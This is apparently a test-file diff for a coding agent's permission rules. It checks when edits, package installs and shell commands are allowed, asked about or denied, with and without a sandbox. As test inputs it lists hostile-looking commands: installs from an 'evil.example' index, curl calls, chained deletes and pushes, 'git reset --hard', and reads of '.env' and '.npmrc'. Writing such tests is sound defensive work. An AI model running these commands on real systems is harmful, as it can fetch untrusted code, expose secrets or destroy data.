@@ -46,15 +46,17 @@ describe('permission rules', () => {
     expect(edit('src/a.js', 'list').effect).toBe('allow')
   })
 
-  it('always asks before deleting, reaching outside or changing secrets, and never touches .git', () => {
+  it('asks before reaching outside or changing secrets, and before deleting unless changes are always allowed, and never touches .git', () => {
+    expect(edit('src/a.js', 'ask', { status: 'deleted' }).reasons.join()).toContain('deletes')
+    expect(edit('src/a.js', 'edits', { status: 'deleted' }), 'Undo brings it back').toEqual({ effect: 'allow', reasons: [] })
     for (const mode of ['ask', 'edits', 'list'] as const) {
-      expect(edit('src/a.js', mode, { status: 'deleted' }).reasons.join()).toContain('deletes')
       for (const p of ['../secret.txt', 'link/a.js', path.join(root, 'app-other', 'a.js')]) expect(edit(p, mode).reasons.join(), p).toContain('outside')
       expect(edit('.env', mode).effect).toBe('ask')
       for (const p of ['.git/config', '.git/hooks/pre-commit', 'sub/.GIT/config']) expect(edit(p, mode).effect, p).toBe('deny')
       expect(edit('a.txt:stream', mode).effect).toBe('deny')
     }
-    expect(ask({ tool: 'edit', action: 'edit', input: { path: 'a' }, resources: ['a'] }).effect).toBe('ask')
+    expect(['ask', 'edits'].map((m) => ask({ tool: 'edit', action: 'edit', input: { path: 'a' }, resources: ['a'] }, m as Mode).effect)).toEqual(['ask', 'allow'])
+    expect(ask({ tool: 'edit', action: 'edit', input: { path: '.env' }, resources: ['.env'] }).effect).toBe('ask')
   })
 
   it('refuses an edit that would write the placeholder over a real secret', () => {
@@ -133,7 +135,21 @@ describe('packages for the project', () => {
     const mixed = 'python -m venv .venv; .\\.venv\\Scripts\\pip install pygame; .\\.venv\\Scripts\\python -c "import pygame"'
     expect([rule(mixed).effect, rule(mixed, 'always', 'always').effect]).toEqual(['ask', 'allow'])
     for (const c of ['npm install -g serve', 'npm install --prefix C:/x a', 'pip install --user x', 'pip install --index-url https://evil.example/simple x', 'pip install git+https://github.com/a/b', 'pip install https://a.example/x.whl', 'npm install https://a.example/x.tgz', 'winget install Python', 'choco install git', 'msiexec /i a.msi', 'npx some-tool', 'npm install; Remove-Item src', 'npm install; git push', 'npm install; curl https://a.example', 'pip install x; winget install y', 'pip uninstall x', 'npm create vite'])
-      expect([c, rule(c, 'always', 'always').effect], c).toEqual([c, 'ask'])
+      expect([c, rule(c, 'always', 'ask').effect, rule(c, 'always', 'always', false).effect], c).toEqual([c, 'ask', 'ask'])
     expect(rule('npm install', 'always', 'always', false).effect, 'never outside the sandbox').toBe('ask')
+  })
+})
+
+describe('"Always allow" for commands in the sandbox', () => {
+  const at = (command: string, o: { online?: boolean; packages?: 'ask' | 'always'; shell?: 'ask' | 'always'; sandboxed?: boolean } = {}) => decide({ action: 'shell', resources: [], tool: 'shell', input: { command }, files: null, outside: false }, folder, { edits: 'always', shell: o.shell ?? 'always', packages: o.packages ?? 'always', commands: [] }, o.sandboxed ?? true, o.online)
+  const CONTAINED = ['rm a.txt', 'Remove-Item -Recurse dist', 'git reset --hard', '$x = $(Get-Date); echo $x', 'echo `a', 'curl https://a.example', 'reg add HKCU\\x', 'npm install -g serve', 'type ..\\b.txt', 'Start-Process a.exe']
+  it('asks nothing that the sandbox contains, so a task can run alone', () => {
+    for (const c of CONTAINED) for (const online of [false, true]) expect([c, at(c, { online })]).toEqual([c, { effect: 'allow', reasons: [] }])
+    for (const c of CONTAINED) expect([c, at(c, { shell: 'ask' }).effect, at(c, { sandboxed: false }).effect], 'not without the permission, and not without a sandbox').toEqual([c, 'ask', 'ask'])
+  })
+  it('still asks about keys, about publishing with the internet on, and about packages that are not allowed', () => {
+    for (const online of [false, true]) for (const c of ['type .env', 'cat .npmrc; rm a']) expect([c, at(c, { online })]).toEqual([c, { effect: 'ask', reasons: ['It may read passwords or keys.'] }])
+    expect([at('npm publish').effect, at('npm publish', { online: true }).reasons]).toEqual(['allow', ['It may push or publish code.']])
+    expect(at('rm a; npm install', { packages: 'ask' }).reasons).toEqual(['It may install software.'])
   })
 })
